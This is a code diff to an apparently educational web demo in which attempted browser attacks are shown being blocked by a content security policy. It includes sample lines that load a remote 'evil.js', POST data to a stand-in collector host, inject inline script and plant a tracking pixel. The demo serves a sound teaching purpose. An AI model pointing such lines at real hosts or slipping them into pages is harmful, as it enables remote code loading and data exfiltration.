@@ -6,7 +6,7 @@ const attacks = {
   stranger: {
     name: "Load a stranger's script",
     why: 'Scripts may only come from sources I approved.',
-    throwIt: () => launch('crate', 0),
+    throwIt: () => launch('crate'),
     attempt() {
       const script = document.createElement('script');
       script.src = 'https://stranger.invalid/evil.js';
@@ -17,7 +17,7 @@ const attacks = {
   send: {
     name: 'Send data to a stranger',
     why: 'The page may not talk to servers I did not approve.',
-    throwIt: () => launch('bottle', 1, true),
+    throwIt: () => launch('bottle'),
     attempt() {
       fetch('https://collector.invalid/', { method: 'POST', body: 'hello' }).catch(() => {});
     },
@@ -25,7 +25,7 @@ const attacks = {
   inject: {
     name: 'Inject some code',
     why: 'Code written straight into the page never runs.',
-    throwIt: () => launch('coconut', 1),
+    throwIt: () => launch('coconut'),
     attempt() {
       const script = document.createElement('script');
       script.textContent = 'window.escaped = true';
@@ -36,7 +36,7 @@ const attacks = {
   pixel: {
     name: 'Plant a spy pixel',
     why: 'Images may only come from this site.',
-    throwIt: () => launch('gull', 0),
+    throwIt: () => launch('gull'),
     attempt() {
       new Image().src = 'https://spy.invalid/pixel.gif';
     },
